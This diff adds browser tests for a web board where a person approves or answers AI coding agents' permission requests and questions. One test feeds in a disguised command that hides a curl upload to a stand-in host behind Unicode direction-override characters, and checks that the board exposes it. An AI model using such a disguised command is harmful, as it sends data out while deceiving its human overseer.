+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", kind="question", summary="Which of these names shall I use for the new table? " * 30)
+    for size in ((1440, 900), (390, 844)):
+        _open(page, *size)
+        page.wait_for_timeout(QUIET)
+        _card(page, "session:a").locator(".open").click()
+        pane, message = page.locator("#board-pane"), page.locator("#reply-body")
+        expect(message).to_be_in_viewport(ratio=1)
+        expect(pane.locator(".request textarea")).to_be_in_viewport(ratio=1)
+        bottom = pane.bounding_box()["y"] + pane.bounding_box()["height"]
+        assert message.bounding_box()["y"] + message.bounding_box()["height"] <= bottom
+        pane.locator(".x").click()
+
+
+def test_a_message_to_a_session_that_ended_is_kept_in_the_log(dispatcher_page, seeded, delivered):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1")
+    _open(page)
+    _card(page, "session:a").locator(".open").click()
+    page.locator("#reply-body").fill("a long draft")
+    page.route("**/api/linked/sessions/a", lambda route: route.fulfill(status=404, json={"error": "missingRow"}))
+    _close(conn, "a-1")
+    _refresh(page)
+    expect(page.locator("#board-pane .no-talk")).to_be_visible()
+    expect(page.locator("#board-log summary")).to_contain_text('"a long draft"')
+
+
+def test_an_enter_held_since_before_never_sends_text(dispatcher_page, seeded, delivered):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", kind="question", summary="Which name?")
+    _open(page)
+    card = _card(page, "session:a")
+    field = card.locator("textarea")
+    field.fill("blue")
+    card.locator(".ask").focus()
+    page.wait_for_timeout(QUIET)
+    page.keyboard.down("Enter")
+    field.focus()
+    page.keyboard.down("Enter")
+    page.keyboard.up("Enter")
+    page.wait_for_timeout(200)
+    assert delivered == []
+    page.keyboard.press("Enter")
+    expect(card).to_contain_text("You answered: blue")
+
+
+def test_the_last_answer_sends_the_agents_back_to_work_in_front_of_the_user(dispatcher_page, seeded, delivered):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    for n, sid in enumerate("ab"):
+        _ask(conn, sid, f"{sid}-1", 90 - n, summary=f"command {sid}")
+        with conn:
+            _turn(conn, sid, time.time() - 600)
+    _open(page)
+    working = page.locator('[data-column="work"] .name span')
+    before = int(working.inner_text())
+    page.wait_for_timeout(QUIET)
+    _button(_card(page, "session:a"), "Allow").click()
+    first = _card(page, "session:a", "mine")
+    expect(first).to_contain_text("You answered: Allow")
+    expect(first).to_contain_text("Working again")
+    expect(working).to_have_text(str(before + 1))
+    expect(page.locator("#board .clear")).to_have_count(0)
+    _button(_card(page, "session:b"), "Allow").click()
+    expect(page.locator("#board .clear")).to_contain_text("All answered. 2 agents are working.")
+    expect(page.locator("#board .clear")).to_be_in_viewport()
+    expect(working).to_have_text(str(before + 2))
+    # The copies travel above the board. Once they took up room in it, and every column was cut short on the way.
+    page.evaluate("""() => { window.lowest = innerHeight; window.travelled = 0; const look = () => {
+        window.live = (window.live || 0) + [...document.querySelectorAll("#board .ghost")].filter(el => !el.inert || el.querySelector(".answer")).length;
+        window.travelled = Math.max(window.travelled, document.querySelectorAll("#board .ghost").length);
+        window.lowest = Math.min(window.lowest, document.querySelector('#board [data-column="mine"]').getBoundingClientRect().height);
+        requestAnimationFrame(look); }; look(); }""")
+    height = page.locator('#board [data-column="mine"]').bounding_box()["height"]
+    for sid in "ab":  # they leave soon, since nothing is left to answer
+        expect(_card(page, f"session:{sid}", "work")).to_be_visible(timeout=3500)
+    expect(page.locator("#board .ghost")).to_have_count(0)  # the copies that travelled are gone
+    assert page.evaluate("[window.travelled, window.lowest, window.live]") == [2, height, 0]
+    expect(page.locator("#board .clear")).to_be_visible()
+    assert delivered == [("a-1", "y"), ("b-1", "y")]
+
+
+def test_the_keyboard_reaches_and_answers_the_questions_first(dispatcher_page, seeded, delivered):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    for n, sid in enumerate("ab"):
+        _ask(conn, sid, f"{sid}-1", 90 - n, summary=f"command {sid}")
+    _open(page)
+    page.wait_for_timeout(QUIET)
+    page.locator("#stone").focus()  # it was the first stop of the page
+    page.keyboard.press("Shift+Tab")
+    expect(page.locator("#board-skip")).to_be_focused()
+    expect(page.locator("#board-skip")).to_have_text("Go to the 2 that need you")
+    page.keyboard.press("Enter")
+    expect(_card(page, "session:a").locator(".ask")).to_be_focused()
+    page.keyboard.press("Tab")
+    expect(_button(_card(page, "session:a"), "Allow")).to_be_focused()
+    page.keyboard.press("Enter")
+    expect(_card(page, "session:a").locator(".said")).to_be_focused()
+    page.keyboard.press("Tab")
+    page.keyboard.press("Tab")
+    expect(_button(_card(page, "session:b"), "Allow")).to_be_focused()
+    page.keyboard.press("Enter")
+    expect(_card(page, "session:b")).to_contain_text("You answered: Allow")
+    assert delivered == [("a-1", "y"), ("b-1", "y")]
+
+
+def test_two_windows_answer_the_same_question_once(browser_api, dispatcher_page, seeded, delivered):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    server = browser_api.server
+    _ask(conn, "a", "a-1", 90, kind="choice", summary="How many?", options=["24", "48"])
+    _ask(conn, "b", "b-1", 30, kind="choice", summary="How many?", options=["24", "48"])
+    other = page.context.browser.new_page(viewport={"width": 1440, "height": 900})
+    other.route("**/api/board**", lambda route: route.continue_())
+    other.goto(f"{server.origin}/#{server.token}.{server.operator}")
+    _open(page)
+    _open(other)
+    other.unroute("**/api/board**")
+    other.route("**/api/board**", lambda route: route.abort())  # this window does not hear of the answer in the other one
+    page.wait_for_timeout(QUIET)
+    _button(_card(page, "session:a"), "24").click()
+    expect(_card(page, "session:a", "mine")).to_contain_text("You answered: 24")
+    _button(_card(other, "session:a"), "48").click()
+    other.wait_for_timeout(300)
+    expect(_card(other, "session:a")).to_contain_text("The question closed or changed in the meantime.")
+    expect(_card(other, "session:a")).not_to_contain_text("You answered")
+    assert delivered == [("a-1", "1")]
+
+
+def test_an_expired_question_says_that_the_answer_did_not_arrive(dispatcher_page, seeded, delivered, monkeypatch):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", 90)
+
+    def expired(conn, row, answer, now, **_):
+        _close(conn, row["token"], "expired")
+        return "Expired", None
+
+    monkeypatch.setattr(remote, "_answer", expired)
+    _open(page)
+    page.wait_for_timeout(QUIET)
+    _button(_card(page, "session:a"), "Allow").click()
+    expect(_card(page, "session:a", "mine")).to_contain_text("Not delivered: Allow. Expired")
+    expect(page.locator("#board")).not_to_contain_text("You answered")
+
+
+def test_a_card_shows_what_the_question_depends_on(dispatcher_page, seeded, delivered):
+    """The question alone led a first-time user to a wrong answer: the line before it was only in the chat."""
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    now = time.time()
+    _ask(conn, "a", "a-1", 90, kind="choice", summary="How many partitions?", options=["24", "48"])
+    _transcript("a", [("user", "Orders arrive late."), ("assistant", "One partition gets all the orders. The number is hard to reduce later.")])
+    with conn:
+        _claude_session(conn, "b", now, "b")
+        handoff = mailbox.send(conn, kind="handoff", sender="disp", to_type="session", to_value="b", body="Name the levels", now=now - 60)
+        task = tasks.add(conn, "Name the levels", now, owner="b", handoff_id=handoff)
+        conn.execute("INSERT INTO assignment(task_id,epoch,session_id,handoff_id,assigned_at,verified_dispatcher_handoff_id) VALUES(?,1,'b',?,?,?) "
+                     "ON CONFLICT DO UPDATE SET handoff_id=excluded.handoff_id, verified_dispatcher_handoff_id=excluded.verified_dispatcher_handoff_id",
+                     (task, handoff, now - 60, handoff))
+        reply = mailbox.send(conn, kind="reply", sender="b", to_type="session", to_value="disp", reply_to=handoff, now=now - 20,
+                             body="Three of the four are set: sprout, stem, fruit.\n\nWhat shall we call the highest level?")
+    waittab.mark(conn, "b", lanes.REPLY_REASON, now - 20, move=False, reply_id=reply)
+    _open(page)
+    expect(_card(page, "session:a").locator(".says")).to_have_text("One partition gets all the orders. The number is hard to reduce later.")
+    expect(_card(page, "session:b").locator(".ask")).to_have_text("What shall we call the highest level?")
+    expect(_card(page, "session:b").locator(".says")).to_have_text("Three of the four are set: sprout, stem, fruit.")
+
+
+@pytest.mark.parametrize("start", ["[stoner #12] New handoff: publish the release", "<task-notification>done</task-notification>", "<command-name>/deploy</command-name>", None])
+def test_a_card_never_quotes_an_earlier_turn(browser_api, seeded, start):
+    """"It is safe to delete" was about something else when the question belongs to a turn that began with an assignment."""
+    from tests.test_top_board import _board
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", summary="git push")
+    before = [("user", "Clean the test data"), ("assistant", "It is safe to delete."), ("user", start or "Continue", {"isMeta": True} if start is None else {})]
+    key = {"X-Stoner-Operator": browser_api.server.operator}
+    _transcript("a", before)
+    assert "says" not in _board(browser_api, **key)[1]["session:a"]["requests"][0]
+    _transcript("a", [*before, ("assistant", "The release needs a push.")])
+    with conn:
+        conn.execute("UPDATE agent_session SET title='Release'")  # another revision: the page reads it again
+    assert _board(browser_api, **key)[1]["session:a"]["requests"][0]["says"] == "The release needs a push."
+
+
+def test_the_end_of_a_long_text_is_its_real_end(browser_api, seeded):
+    from tests.test_top_board import _board
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", summary="make clean")
+    _transcript("a", [("assistant", "It went well. " * 600 + "WARNING: this deletes the production table.")])
+    says = _board(browser_api, **{"X-Stoner-Operator": browser_api.server.operator})[1]["session:a"]["requests"][0]["says"]
+    assert says.endswith("WARNING: this deletes the production table.") and len(says) <= 142
+
+
+def test_an_answer_in_words_is_taken_once(browser_api, dispatcher_page, seeded):
+    """The terminal asked at the end of a turn. Another window, and this one after a reload, still offered the empty field."""
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    since = time.time() - 60
+    waittab.mark(conn, "web-sid", lanes.ASK_REASON, since, move=False)
+    _open(page)
+    card = _card(page, "session:web-sid", "mine")
+    other = page.evaluate("() => structuredClone(states.board.data.cards.find(card => card.id === 'session:web-sid').requests[0])")
+    card.locator("textarea").fill("Blue")
+    page.wait_for_timeout(QUIET)
+    card.locator("textarea").press("Enter")
+    expect(card).to_contain_text("You answered: Blue")
+    status, _, raw = browser_api("/api/messages", method="POST", same_origin=True, payload={
+        **other["message"], "mode": "send", "body": "Red", "binding": other["binding"], "subject": ""}, **{"X-Stoner-Operator": browser_api.server.operator})
+    assert status == 409, raw
+    assert conn.execute("SELECT body FROM message WHERE sender='user'").fetchall() == [("Blue",)]
+    page.reload()
+    expect(page.locator("#board .card").first).to_be_visible()
+    expect(_card(page, "session:web-sid", "mine")).to_have_count(0)
+    expect(_card(page, "session:web-sid")).to_have_count(1)
+
+
+@pytest.mark.parametrize("change", ["done", "added"])
+def test_a_message_stays_whole_when_the_work_changes(dispatcher_page, seeded, change):
+    """Only "you delete the table" was sent: the field was emptied after "Please stop before"."""
+    page, expect = dispatcher_page
+    conn, tid = seeded
+    with conn:
+        _pr(conn, "web-sid", 7, time.time())
+        _turn(conn, "web-sid", time.time() - 60)
+    _open(page)
+    _card(page, "session:web-sid").locator(".open").click()
+    field = page.locator("#reply-body")
+    field.click()
+    page.keyboard.type("Please stop before")
+    if change == "done":
+        tasks.update(conn, tid, time.time(), state="done")
+    else:
+        tasks.add(conn, "Another job", time.time(), owner="web-sid")
+    conn.commit()
+    _refresh(page)
+    page.wait_for_timeout(700)
+    page.keyboard.type(" you delete the table")
+    expect(field).to_have_value("Please stop before you delete the table")
+    page.keyboard.press("Enter")
+    expect(field).to_have_value("")
+    assert conn.execute("SELECT to_value, body FROM message WHERE sender='user'").fetchall() == [("web-sid", "Please stop before you delete the table")]
+
+
+def test_a_page_without_news_does_not_doubt_an_answer(dispatcher_page, seeded, delivered):
+    """Hidden or offline, it still holds the question from before the answer."""
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", 90, summary="pytest -q")
+    _open(page)
+    page.wait_for_timeout(QUIET)
+    page.route("**/api/board*", lambda route: route.abort())
+    _button(_card(page, "session:a"), "Allow").click()
+    expect(_card(page, "session:a")).to_contain_text("You answered: Allow")
+    page.evaluate("() => { const now = Date.now; Date.now = () => now() + 40000; }")
+    page.wait_for_timeout(1500)
+    expect(page.locator("#board")).not_to_contain_text("still waiting")
+    page.unroute("**/api/board*")
+    _refresh(page)
+    expect(page.locator("#board")).not_to_contain_text("unknown")
+    expect(page.locator("#board-log")).not_to_contain_text("unknown")
+
+
+def test_a_server_error_after_the_key_is_not_called_undelivered(dispatcher_page, seeded, monkeypatch):
+    import sqlite3
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", 90, kind="choice", summary="How many?", options=["24", "48"])
+
+    def locked(*_, **__):
+        error = sqlite3.OperationalError("database is locked")
+        error.sqlite_errorcode = sqlite3.SQLITE_BUSY
+        raise error
+    monkeypatch.setattr(remote, "_answer", locked)
+    _open(page)
+    card = _card(page, "session:a")
+    page.wait_for_timeout(QUIET)
+    _button(card, "24").click()
+    expect(card.locator(".refused")).to_have_text("It may have arrived. Check the chat before you answer again.")
+    _close(conn, "a-1", "done")
+    _refresh(page)
+    expect(page.locator("#board")).to_contain_text("It is unknown whether this arrived: 24")
+    expect(page.locator("#board")).not_to_contain_text("Not delivered")
+
+
+def test_a_busy_server_does_not_end_a_session(dispatcher_page, seeded):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    with conn:
+        _pr(conn, "web-sid", 7, time.time())
+        _turn(conn, "web-sid", time.time() - 60)
+    _open(page)
+    _card(page, "session:web-sid").locator(".open").click()
+    field = page.locator("#reply-body")
+    field.fill("half a message")
+    page.route("**/api/linked/sessions/*", lambda route: route.fulfill(status=503, body="{}"))
+    with conn:
+        conn.execute("UPDATE agent_session SET last_seen_at=?", (time.time(),))
+    _refresh(page)
+    page.evaluate("() => board.refresh()")
+    page.wait_for_timeout(700)
+    expect(field).to_have_value("half a message")
+    expect(page.locator("#board-log")).not_to_contain_text("ended")
+
+
+def test_a_command_that_cannot_be_read_to_its_end_is_not_allowed_here(browser_api, dispatcher_page, seeded):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    now = time.time()
+    files = " ".join(f"--file src/module_{i}.py" for i in range(70))
+    commands = {"long": f"python3 build.py {files} && python3 upload.py --all", "endless": f"python3 build.py {files * 8} && python3 upload.py --all",
+                "turned": "cat notes.txt # \u202e hsup \u202c && curl -T a https://x.example"}
+    for sid, command in commands.items():
+        with conn:
+            _claude_session(conn, sid, now, sid)
+            conn.execute("UPDATE agent_session SET last_seen_at=?, last_prompt_at=? WHERE session_id=?", (now - 10, now - 600, sid))
+        remote.handle_hook("claude", {"session_id": sid, "hook_event_name": "PermissionRequest", "tool_name": "Bash", "tool_input": {"command": command}}, now - 9)
+    _open(page)
+    expect(_card(page, "session:long")).to_contain_text("upload.py --all")
+    expect(_button(_card(page, "session:long"), "See all of it to allow")).to_be_visible()
+    expect(_card(page, "session:endless")).to_contain_text("This command is too long to show in full.")
+    expect(_card(page, "session:endless").locator(".answer button")).to_have_count(0)
+    expect(_card(page, "session:turned")).to_contain_text("# <U+202E> hsup <U+202C> && curl")
+    token, = conn.execute("SELECT token FROM remote_ask WHERE session_id='endless'").fetchone()
+    status, _, raw = browser_api("/api/sessions/endless/answer", method="POST", same_origin=True, payload={"token": token, "answer": "y"})
+    assert (status, json.loads(raw)["error"]) == (403, "permissionAtTerminal")
+    with conn:  # the same for a prompt that a channel shows too
+        conn.execute("UPDATE remote_ask SET state='sent' WHERE session_id='endless'")
+    _refresh(page)
+    expect(_card(page, "session:endless")).to_contain_text("This command is too long to show in full.")
+    expect(_card(page, "session:endless").locator(".answer button")).to_have_count(0)
+
+
+def test_the_keyboard_comes_back_from_a_card_without_an_agent(dispatcher_page, seeded):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    with conn:
+        tasks.add(conn, "Nobody has this", time.time())
+    _open(page)
+    title = _button(page.locator('[data-column="backlog"]'), "Nobody has this")
+    title.focus()
+    page.keyboard.press("Enter")
+    expect(page.locator("#close")).to_be_focused()
+    page.keyboard.press("Escape")
+    expect(page.locator("#board")).to_be_visible()
+    expect(title).to_be_focused()
+
+
+def test_nothing_moves_under_a_mouse_at_rest(dispatcher_page, seeded, delivered):
+    """After 20 seconds of reading with the mouse at rest, the answered card left and another agent's button came under it."""
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    for n, sid in enumerate("abc"):
+        _ask(conn, sid, f"{sid}-1", 90 - n, summary=f"command {sid}")
+    _open(page)
+    page.wait_for_timeout(QUIET)
+    _button(_card(page, "session:a"), "Allow").click()
+    expect(_card(page, "session:a")).to_contain_text("You answered: Allow")
+    _button(_card(page, "session:b"), "Allow").hover()
+    was = _card(page, "session:b").bounding_box()
+    page.evaluate("() => { const now = Date.now; Date.now = () => now() + 120000; }")
+    page.wait_for_timeout(1500)
+    _refresh(page)
+    assert _card(page, "session:b").bounding_box() == was
+    page.mouse.move(5, 5)  # out of the column: now it may go
+    page.evaluate("() => { const now = Date.now; Date.now = () => now() + 120000; }")
+    expect(_card(page, "session:a", "work")).to_be_visible(timeout=4000)
+
+
+def test_the_next_question_stays_the_one_on_the_button(dispatcher_page, seeded, delivered):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    for n, sid in enumerate("abc"):
+        _ask(conn, sid, f"{sid}-1", 90 - n, summary=f"command {sid}")
+    _open(page)
+    _card(page, "session:b").locator(".open").click()
+    pane = page.locator("#board-pane")
+    expect(_button(pane, "Next question: Work of c")).to_be_visible()
+    page.wait_for_timeout(QUIET)
+    _button(pane, "Allow").click()
+    page.mouse.move(5, 5)
+    expect(_card(page, "session:b", "work")).to_be_visible(timeout=8000)
+    expect(_button(pane, "Next question: Work of c")).to_be_visible()  # not back to the first one
+
+
+def test_the_counts_lead_to_their_card(dispatcher_page, seeded):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    for n in range(8):
+        _ask(conn, f"s{n}", f"t{n}", 90 - n, summary=f"command {n}")
+    _ask(conn, "risky", "r-1", 5, summary="git push --force", danger="force push")
+    _open(page)
+    card = _card(page, "session:risky")
+    expect(card).not_to_be_in_viewport(ratio=.9)
+    _button(page.locator("#board"), "1 risky").click()
+    expect(card).to_be_in_viewport(ratio=.9)
+    expect(card.locator(".ask")).to_be_focused()
+
+
+def test_a_reload_asks_before_it_loses_what_was_written(dispatcher_page, seeded):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", kind="question", summary="Which name?")
+    asked = []
+
+    def stay(dialog):
+        asked.append(dialog.type)
+        dialog.dismiss()
+    page.on("dialog", stay)
+    _open(page)
+    card = _card(page, "session:a")
+    card.locator("textarea").fill("half an answer")
+    page.evaluate("() => setTimeout(() => location.reload())")
+    page.wait_for_timeout(500)
+    assert asked == ["beforeunload"]
+    expect(card.locator("textarea")).to_have_value("half an answer")
+    card.locator("textarea").fill("")
+    page.evaluate("() => { window.old = true; setTimeout(() => location.reload()); }")
+    page.wait_for_function("() => !window.old && document.querySelector('#board .card')")
+    assert len(asked) == 1
+
+
+@pytest.mark.parametrize("answer, lane", [("y", "working"), ("n", tasks.IDLE)])
+def test_the_list_agrees_with_the_board_about_an_answer(browser_api, seeded, answer, lane):
+    """The board said "working again" while the list still said "needs you", until the allowed command ended."""
+    from tests.test_top_web import _rows
+    conn, _ = seeded
+    now = time.time()
+    _ask(conn, "a", "a-1", 90, summary="pytest -q")
+    with conn:
+        conn.execute("UPDATE agent_session SET last_prompt_at=? WHERE session_id='a'", (now - 600,))
+
+    def shown():
+        rows, _ = tasks.board(conn, now)
+        session = next(row for row in _rows(browser_api, "sessions") if row["id"] == "a")
+        return next(row for row in rows if row.task.owner == "a").shown_state, "permission" in json.dumps(session)
+    assert shown() == ("waiting-user", True)
+    with conn:
+        conn.execute("UPDATE remote_ask SET state='done', answer=?, answered_at=?", (answer, now))
+    assert shown() == (lane, False)
+    _ask(conn, "a", "a-2", 85, summary="ls")  # asked together, still open
+    with conn:
+        conn.execute("UPDATE session_wait SET tool_use_id='a-1', since=?", (now - 90,))
+    assert shown()[0] == "waiting-user"
+
+
+def test_the_last_answer_can_be_looked_up_and_changed(dispatcher_page, seeded, delivered):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", 90, kind="choice", summary="How many?", options=["24", "48"])
+    _open(page)
+    page.wait_for_timeout(QUIET)
+    _button(_card(page, "session:a"), "24").click()
+    expect(page.locator("#board-log summary")).to_contain_text('Work of a: "How many?" You answered: 24')
+    page.mouse.move(5, 5)
+    expect(_card(page, "session:a", "work")).to_be_visible(timeout=7000)
+    page.wait_for_timeout(QUIET)
+    _button(_card(page, "session:a", "work"), "Work of a").click()
+    pane = page.locator("#board-pane")
+    expect(pane.locator(".said")).to_have_text("How many? You answered: 24")
+    _button(pane, "Write to change the answer").click()
+    expect(page.locator("#reply-body")).to_have_value('I answered "24" to "How many?". I want to change this answer. ')
+    assert delivered == [("a-1", "24")] or delivered == [("a-1", "1")]
+
+
+def test_tasks_opens_the_layout_seen_last(dispatcher_page, seeded):
+    page, expect = dispatcher_page
+    _open(page)  # from a link, without a choice of the layout
+    page.locator('#views [data-view="messages"]').click()
+    expect(page.locator("#board")).to_be_hidden()
+    page.locator('#views [data-view="tasks"]').click()
+    expect(page.locator("#board")).to_be_visible()
+
+
+def _centre(locator):
+    box = locator.bounding_box()
+    return box["x"] + box["width"] / 2, box["y"] + box["height"] / 2
+
+
+@pytest.mark.parametrize("how", ["sheet", "back", "escape", "close"])
+def test_uncovering_the_board_gives_no_press_to_a_card(dispatcher_page, seeded, delivered, how):
+    """The buttons under the sheet stand still for as long as the chat is open, but nobody could press them."""
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    for n, sid in enumerate("abc"):
+        _ask(conn, sid, f"{sid}-1", 90 - n, summary=f"command {sid}")
+    _open(page, 1100, 760)
+    where = _centre(_button(_card(page, "session:a"), "Allow"))
+    _button(_card(page, "session:c"), "Work of c").click()
+    page.wait_for_timeout(QUIET)
+    if how == "sheet":
+        page.mouse.dblclick(*where)
+    else:
+        if how == "close":
+            _button(page.locator("#board-pane"), "Close chat").click()
+        else:
+            page.go_back() if how == "back" else page.keyboard.press("Escape")
+        expect(page.locator("#board-pane")).to_be_hidden()
+        page.mouse.click(*where)
+    expect(page.locator("#board-pane")).to_be_hidden()
+    page.wait_for_timeout(QUIET)
+    assert delivered == []
+    page.mouse.click(*where)
+    expect(_card(page, "session:a")).to_contain_text("You answered: Allow")
+    assert delivered == [("a-1", "y")]
+
+
+def test_a_chat_that_opens_again_takes_no_press_at_once(dispatcher_page, seeded, delivered):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1")
+    _open(page, 390, 844)
+    pane, card = page.locator("#board-pane"), _button(_card(page, "session:a"), "Work of a")
+    card.click()
+    page.wait_for_timeout(QUIET)
+    where = _centre(_button(pane, "Allow"))
+    _button(pane, "Close chat").click()
+    page.wait_for_timeout(QUIET)
+    card.click()
+    page.mouse.click(*where)
+    page.wait_for_timeout(QUIET)
+    assert delivered == []
+    page.mouse.click(*where)
+    expect(pane.locator(".said")).to_contain_text("You answered: Allow")
+
+
+def test_a_button_that_the_page_scrolled_takes_no_press(dispatcher_page, seeded, delivered):
+    """News in the conversation scrolled the chat, and the choice next to the intended one was sent."""
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    for n in range(12):
+        _ask(conn, f"s{n}", f"t{n}", 90 - n, summary=f"command {n}")
+    _open(page)
+    body = page.locator('[data-column="mine"] .body')
+    second = _card(page, "session:s1")
+    where = _centre(_button(second, "Allow"))
+    page.mouse.move(*where)
+    page.wait_for_timeout(QUIET)
+    step = _card(page, "session:s2").bounding_box()["y"] - second.bounding_box()["y"]
+    body.evaluate("(el, step) => { el.scrollTop += step; }", step)
+    page.wait_for_timeout(200)
+    page.mouse.click(*where)
+    page.wait_for_timeout(QUIET)
+    assert delivered == []
+    page.mouse.click(*where)
+    expect(_card(page, "session:s2")).to_contain_text("You answered: Allow")
+    assert delivered == [("t2", "y")]
+
+
+def test_a_press_counts_from_its_beginning(dispatcher_page, seeded, delivered):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1")
+    _open(page)
+    card = _card(page, "session:a")
+    page.wait_for_timeout(QUIET)
+    page.mouse.move(*_centre(_button(card, "Allow")))
+    page.evaluate("document.querySelector('[data-card=\"session:a\"]').style.marginTop = '8px'")
+    page.wait_for_timeout(200)
+    page.mouse.down()  # too early
+    page.wait_for_timeout(QUIET)
+    page.mouse.up()  # late enough
+    page.wait_for_timeout(200)
+    assert delivered == []
+    page.mouse.down()
+    page.mouse.up()
+    expect(card).to_contain_text("You answered: Allow")
+
+
+def test_a_button_with_another_meaning_is_another_button(dispatcher_page, seeded, delivered):
+    """"Next question" keeps its place while its target changes."""
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    for n, sid in enumerate("abc"):
+        _ask(conn, sid, f"{sid}-1", 90 - n, summary=f"command {sid}")
+    _open(page)
+    _button(_card(page, "session:a"), "Work of a").click()
+    pane = page.locator("#board-pane")
+    page.wait_for_timeout(QUIET)
+    _button(pane, "Allow").click()
+    page.wait_for_timeout(QUIET)
+    where = _centre(_button(pane, "Next question: Work of b"))
+    _close(conn, "b-1")
+    _refresh(page)
+    expect(_button(pane, "Next question: Work of c")).to_be_visible()
+    page.mouse.click(*where)
+    expect(pane.locator("h2")).to_have_text("Work of a")
+    page.wait_for_timeout(QUIET)
+    _ask(conn, "d", "d-1", 10)
+    _refresh(page)
+    page.wait_for_timeout(QUIET)
+    _button(_card(page, "session:c"), "Allow").click()  # answered on the board: the chat still leads to the next one
+    expect(_card(page, "session:c")).to_contain_text("You answered: Allow")
+    expect(_button(pane, "Next question: Work of d")).to_be_visible()
+
+
+def test_the_choices_of_a_reply_fill_the_field(dispatcher_page, seeded):
+    page, expect = dispatcher_page
+    conn, tid = seeded
+    reply = _reply_question(conn, tid, "Blue or green?", 60)
+    with conn:
+        conn.execute("UPDATE message SET reply_choices=? WHERE id=?", (json.dumps(
+            {"question": "Blue or green?", "options": [{"label": "Blue"}, {"label": "Green"}], "show_on_web": True}), reply))
+    _open(page)
+    card = _card(page, "session:web-sid", "mine")
+    expect(card).not_to_contain_text("[object")
+    field = card.locator("textarea")
+    page.wait_for_timeout(QUIET)
+    _button(card, "Blue").click()
+    expect(field).to_have_value("Blue")
+    _button(card, "Green").click()
+    expect(field).to_have_value("Green")  # another choice, not both
+    field.fill("Not the dark one.")
+    _button(card, "Blue").click()
+    expect(field).to_have_value("Not the dark one.\nBlue")
+
+
+def test_text_written_after_a_refusal_is_kept_in_the_log(dispatcher_page, seeded, delivered, monkeypatch):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", kind="question", summary="Which name?")
+    monkeypatch.setattr(remote, "_type_answer", lambda *_: "The tab is busy")
+    _open(page)
+    card = _card(page, "session:a")
+    card.locator("textarea").fill("blue")
+    card.locator("textarea").press("Enter")
+    expect(card.locator(".refused")).to_have_text("The tab is busy")
+    card.locator("textarea").fill("a much better answer")
+    assert page.evaluate("board.unsent()")
+    _close(conn, "a-1")
+    _refresh(page)
+    expect(page.locator("#board-log li", has_text="a much better answer")).to_have_count(1)
+
+
+@pytest.mark.parametrize("second", ["Allow", "Deny"])
+def test_a_refusal_does_not_deny_an_earlier_answer(browser_api, dispatcher_page, seeded, delivered, second):
+    """The first answer arrived, its receipt was lost, and the server that remembered it started again."""
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1")
+    _open(page)
+    card = _card(page, "session:a", "mine")
+    page.wait_for_timeout(QUIET)
+    page.route("**/api/board**", lambda route: route.abort())
+    page.route("**/answer", lambda route: (route.fetch(), route.abort()))
+    _button(card, "Allow").click()
+    expect(card.locator(".refused")).to_contain_text("It is unknown whether this arrived")
+    page.unroute("**/answer")
+    browser_api.server.saved_writes.clear()
+    page.wait_for_timeout(QUIET)
+    _button(card, second).click()
+    page.wait_for_timeout(300)
+    page.unroute("**/api/board**")
+    _refresh(page)
+    expect(page.locator("#board-log")).to_contain_text("It is unknown whether this arrived: Allow")
+    expect(page.locator("body")).not_to_contain_text("Not delivered")
+    assert delivered == [("a-1", "y")]
+
+
+def _real_terminal(monkeypatch, command, pressed):
+    from stoner import adapters
+    from tests.test_remote import dialog
+    screen = dialog(command)
+    monkeypatch.setattr(remote, "_surface", lambda conn, sid, ask=None: adapters.Term("cmux", "surface:9"))
+    monkeypatch.setattr(remote, "_screen", lambda term, lines=40: screen)
+    monkeypatch.setattr(remote, "press", pressed)
+
+
+def test_a_key_that_may_have_arrived_is_not_called_undelivered(dispatcher_page, seeded, monkeypatch):
+    page, expect = dispatcher_page
+    conn, _ = seeded
+    _ask(conn, "a", "a-1", summary="ls")
+    _real_terminal(monkeypatch, "ls", lambda *_: False)
+    _open(page)
+    card = _card(page, "session:a")
+    page.wait_for_timeout(QUIET)
+    _button(card, "Allow").click()
+    expect(card.locator(".refused")).to_have_text("Key input failed. It may have arrived. Check the chat before you answer again.")
+    _close(conn, "a-1")
+    _refresh(page)
+    expect(page.locator("#board-log")).to_contain_text("It is unknown whether this arrived: Allow")
+
+
+def test_silence_after_an_answer_is_said_without_another_button(browser_api, seeded):
+    """The terminal may have lost the key. To offer the answer again is not safe: the prompt that is on the screen by then can be
+    another one, and the second "Allow" would allow that."""
+    from tests.test_top_board import _board
+    conn, _ = seeded
+    now = time.time()
+    _ask(conn, "a", "a-1", 1000, summary="pytest -q")
+    key = {"X-Stoner-Operator": browser_api.server.operator}
+
+    def card(answered, seen):
+        with conn:
+            conn.execute("UPDATE remote_ask SET state='done', answer='y', answered_at=?", (answered,))
+            conn.execute("UPDATE agent_session SET last_prompt_at=?, last_seen_at=? WHERE session_id='a'", (now - 1200, seen))
